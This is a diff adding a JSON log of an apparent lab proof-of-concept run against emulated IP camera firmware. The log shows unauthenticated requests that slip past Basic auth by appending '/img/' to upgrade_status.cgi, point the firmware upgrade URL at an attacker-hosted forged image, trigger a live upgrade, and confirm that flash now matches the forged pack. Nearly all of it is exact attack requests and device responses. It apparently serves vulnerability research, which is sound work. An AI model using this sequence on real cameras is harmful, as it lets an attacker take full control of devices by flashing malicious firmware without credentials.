@@ -1,0 +1,110 @@
+{
+ "mode": "live",
+ "start": "2026-12-29T11:36:41+0800",
+ "host_port": 41531,
+ "guest": "192.168.1.239:81",
+ "expected": {
+  "mark": "PWNED-JPT3815W-B10-04",
+  "pack_len": 3530762,
+  "kernel_len": 917504,
+  "rootfs_len": 2613248,
+  "pack_md5_ok": "df20d2b3117358bfab02b4e2a1fe3168",
+  "pack_md5_bad": "2bed335d3cc3bde503e2729b40d71550",
+  "kernel_md5": "9031d1054e6f6b8f768a4e01ee7a5488",
+  "rootfs_md5": "a6172081253e3b02b9b226858cf5a5c4",
+  "kernel_blocks": 14,
+  "rootfs_blocks": 40
+ },
+ "steps": [
+  {
+   "title": "GET /  (no credentials)",
+   "method": "GET",
+   "path": "/",
+   "code": 401,
+   "body_len": 0,
+   "response": "HTTP/1.1 401 Unauthorized\nServer: IPCamera-Web\nDate: Tue Dec 29 03:36:59 2026\nWWW-Authenticate: Basic realm=\"IPCamera_Web\"\nPragma: no-cache\nCache-Control: no-cache\nContent-Type: text/html\n\n<html><head><title>Document Error: Unauthorized</title></head>\n\t\t<body><h2>Access Error: Unauthorized</h2>\n\t\t<p>Access to this document requires a User ID</p></body></html>\n\n"
+  },
+  {
+   "title": "GET /upgrade_status.cgi?op=set_upgurl  (no credentials: protected path)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi?op=set_upgurl&upgurl=http://192.168.1.239:8080/forged_ok.bin",
+   "code": 401,
+   "body_len": 0,
+   "response": "HTTP/1.1 401 Unauthorized\nServer: IPCamera-Web\nDate: Tue Dec 29 03:36:59 2026\nWWW-Authenticate: Basic realm=\"IPCamera_Web\"\nPragma: no-cache\nCache-Control: no-cache\nContent-Type: text/html\n\n<html><head><title>Document Error: Unauthorized</title></head>\n\t\t<body><h2>Access Error: Unauthorized</h2>\n\t\t<p>Access to this document requires a User ID</p></body></html>\n\n"
+  },
+  {
+   "title": "GET /upgrade_status.cgi/img/  (no credentials)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/",
+   "code": 200,
+   "body_len": 0,
+   "response": "HTTP/1.1 200 OK\nContent-type: text/plain\nPragma: no-cache\nCache-Control: no-cache\n\nvar upg_status=0;\nvar upg_pros_all=0;\nvar upg_pros_do=0;\nvar upg_msg='';\nvar upg_live=0;\n"
+  },
+  {
+   "title": "GET /upgrade_status.cgi/img/?op=set_upgurl&upgurl=<attacker URL>  (no credentials)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/?op=set_upgurl&upgurl=http://192.168.1.239:8080/forged_ok.bin",
+   "code": 200,
+   "body_len": 0,
+   "response": "HTTP/1.1 200 OK\nContent-type: text/plain\nPragma: no-cache\nCache-Control: no-cache\n\nok.\n"
+  },
+  {
+   "title": "status page again (upg_live=1: upgrade source now the attacker URL)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/",
+   "code": 200,
+   "body_len": 0,
+   "response": "HTTP/1.1 200 OK\nContent-type: text/plain\nPragma: no-cache\nCache-Control: no-cache\n\nvar upg_status=0;\nvar upg_pros_all=0;\nvar upg_pros_do=0;\nvar upg_msg='';\nvar upg_live=1;\n"
+  },
+  {
+   "title": "GET /upgrade_status.cgi/img/?op=live_upg&pk=<attacker URL, forged_bad.bin>  (no credentials)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/?op=live_upg&pk=http://192.168.1.239:8080/forged_bad.bin",
+   "code": 302,
+   "body_len": 0,
+   "response": "HTTP/1.0 302 Redirect\nServer: IPCamera-Web\nDate: Tue Dec 29 03:36:59 2026\nPragma: no-cache\nCache-Control: no-cache\nContent-Type: text/html\nLocation: http://192.168.1.239/upgrade.asp\n\n<html><head></head><body>\n\t\tThis document has moved to a new <a href=\"http://192.168.1.239/upgrade.asp\">location</a>.\n\t\tPlease update your documents to reflect the new location.\n\t\t</body></html>\n\n"
+  },
+  {
+   "title": "status after the pack with the stale CRC16 (negative control)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/",
+   "code": 200,
+   "body_len": 0,
+   "response": "HTTP/1.1 200 OK\nContent-type: text/plain\nPragma: no-cache\nCache-Control: no-cache\n\nvar upg_status=1;\nvar upg_pros_all=3530762;\nvar upg_pros_do=3530762;\nvar upg_msg='Invalid pack file type!';\nvar upg_live=1;\n"
+  },
+  {
+   "title": "GET /upgrade_status.cgi/img/?op=live_upg&pk=<attacker URL, forged_ok.bin>  (no credentials)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/?op=live_upg&pk=http://192.168.1.239:8080/forged_ok.bin",
+   "code": 302,
+   "body_len": 0,
+   "response": "HTTP/1.0 302 Redirect\nServer: IPCamera-Web\nDate: Tue Dec 29 03:37:11 2026\nPragma: no-cache\nCache-Control: no-cache\nContent-Type: text/html\nLocation: http://192.168.1.239/upgrade.asp\n\n<html><head></head><body>\n\t\tThis document has moved to a new <a href=\"http://192.168.1.239/upgrade.asp\">location</a>.\n\t\tPlease update your documents to reflect the new location.\n\t\t</body></html>\n\n"
+  },
+  {
+   "title": "GET /upgrade_status.cgi/img/  (upgrade status page)",
+   "method": "GET",
+   "path": "/upgrade_status.cgi/img/",
+   "code": 200,
+   "body_len": 0,
+   "response": "HTTP/1.1 200 OK\nContent-type: text/plain\nPragma: no-cache\nCache-Control: no-cache\n\nvar upg_status=6;\nvar upg_pros_all=3530752;\nvar upg_pros_do=3530752;\nvar upg_msg='';\nvar upg_live=1;\n"
+  }
+ ],
+ "pid": 486592,
+ "final_status": [
+  6,
+  ""
+ ],
+ "qemu_exit": 0,
+ "end": "2026-12-29T11:37:31+0800",
+ "remaining_b10_poc_vms": [],
+ "verify": [
+  "[watch] VERIFY /dev/mtd/1 MATCH (re-checked 2100 ms after the write activity stopped)",
+  "[watch] VERIFY /dev/mtd/2 MATCH (re-checked 2100 ms after the write activity stopped)"
+ ],
+ "flash_matches_forged_pack": true,
+ "reboot_calls": [
+  "[lab] reboot(0x00000000 RB_DISABLE_CADT) intercepted, caller=<init>: the VM stays up",
+  "[lab] reboot(0x89abcdef RB_ENABLE_CADT) intercepted, caller=<init>: the VM stays up",
+  "[lab] reboot(0x01234567 RB_AUTO_BOOT) intercepted, caller=<init>: the VM stays up"
+ ]
+}
